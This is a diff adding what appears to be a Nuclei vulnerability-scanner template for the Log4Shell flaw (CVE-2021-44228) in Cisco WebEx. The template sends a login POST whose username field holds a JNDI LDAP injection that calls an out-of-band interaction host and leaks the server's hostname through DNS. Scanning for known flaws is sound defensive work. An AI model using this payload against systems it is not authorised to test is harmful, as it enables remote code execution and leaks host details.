@@ -1,0 +1,49 @@
+id: cisco-webex-log4j-rce
+info:
+  name: Cisco WebEx - Remote Code Execution (Apache Log4j)
+  severity: critical
+  tags:
+  - cve
+  - cve2021
+  - rce
+  - jndi
+  - log4j
+  - cisco
+  - webex
+  - oast
+  - kev
+  - vuln
+  cve: CVE-2021-44228
+requests:
+- raw:
+  - 'POST /orion/login?siteurl=meet HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Origin: {{RootURL}}
+
+    Referer: {{RootURL}}/orion/login?siteurl=meet&rnd=0.1359184728177283
+
+    X-Requested-With: XMLHttpRequest
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    type=getFailureTimes&username=${jndi:ldap://${:-{{rand1}}}${:-{{rand2}}}.${hostName}.username.{{interactsh-url}}/{{str}}}&bAjax=true
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: all
+    condition: or
+    words:
+    - dns
+  - type: regex
+    part: all
+    condition: or
+    regex:
+    - \d{6}\.([a-zA-Z0-9\.\-]+)\.([a-z0-9]+)\.([a-z0-9]+)\.([a-z0-9]+)\.\w+
+fingerprint:
+  technologies:
+  - cisco
